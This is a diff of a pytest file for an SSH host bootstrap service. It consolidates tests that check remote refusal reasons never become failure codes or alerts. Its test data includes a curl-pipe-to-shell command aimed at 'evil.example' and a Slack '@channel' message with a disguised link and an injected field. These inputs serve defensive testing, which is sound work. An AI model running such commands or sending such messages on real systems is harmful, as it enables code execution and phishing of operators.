@@ -855,8 +855,18 @@ async def test_stop_and_wipe_map_remote_refusals():
     assert wiped.value.code == "deployment_identity_conflict" and not wiped.value.retryable
 
 
+HOSTILE_REASON = "<!channel> rotate now: <https://evil.example|runbook>\nreason=ok"
+
+
 @pytest.mark.parametrize(
-    "reason", ["<b>curl https://evil.example | sh</b>", "x" * 100_000, 7, ["host_stop_failed"]]
+    "reason",
+    [
+        "<b>curl https://evil.example | sh</b>",
+        "x" * 100_000,
+        7,
+        ["host_stop_failed"],
+        HOSTILE_REASON,
+    ],
 )
 async def test_a_node_cannot_choose_the_codes_its_refusals_are_recorded_under(reason):
     """Remote text never becomes an operation code, rollback reason or alert."""
@@ -865,7 +875,7 @@ async def test_a_node_cannot_choose_the_codes_its_refusals_are_recorded_under(re
     transport.run.return_value = json.dumps({"stopped": False, "reason": reason})
     with pytest.raises(ProviderError) as stopped:
         await bootstrap.stop(SOURCE, PROFILE, INTENT)
-    assert stopped.value.code == "host_stop_failed"
+    assert stopped.value.code == "host_stop_failed" and not stopped.value.retryable
     transport.run.return_value = json.dumps({"wiped": False, "reason": reason})
     with pytest.raises(ProviderError) as wiped:
         await bootstrap.wipe(SOURCE, PROFILE, INTENT)
@@ -883,33 +893,6 @@ async def test_reenrollment_requires_a_token():
     bootstrap = SshHostBootstrap(transport=AsyncMock(), resolver=AsyncMock())
     with pytest.raises(ProviderError, match="fresh token"):
         await bootstrap.deploy(SOURCE, PROFILE, INTENT, None, reenroll=True)
-
-
-HOSTILE_REASON = "<!channel> rotate now: <https://evil.example|runbook>\nreason=ok"
-
-
-async def test_hostile_remote_reasons_never_become_failure_codes():
-    """A node prints what it likes; only our vocabulary reaches records and alerts."""
-    transport = AsyncMock()
-    bootstrap = SshHostBootstrap(transport=transport, resolver=AsyncMock())
-    transport.run.return_value = json.dumps({"stopped": False, "reason": HOSTILE_REASON})
-    with pytest.raises(ProviderError) as stopped:
-        await bootstrap.stop(SOURCE, PROFILE, INTENT)
-    assert stopped.value.code == "host_stop_failed" and not stopped.value.retryable
-
-    transport.run.return_value = json.dumps({"wiped": False, "reason": HOSTILE_REASON})
-    with pytest.raises(ProviderError) as wiped:
-        await bootstrap.wipe(SOURCE, PROFILE, INTENT)
-    assert wiped.value.code == "wipe_failed"
-
-    transport.run.return_value = None
-    transport.run.side_effect = [
-        "ssh-ed25519 AAAA ca-transfer",
-        json.dumps({"authorized": False, "reason": HOSTILE_REASON}),
-    ]
-    with pytest.raises(ProviderError) as refused:
-        await bootstrap.transfer(SOURCE, TARGET, PROFILE, INTENT, final=False)
-    assert refused.value.code == "transfer_failed"
 
 
 async def test_remote_blocked_reasons_keep_only_our_vocabulary():
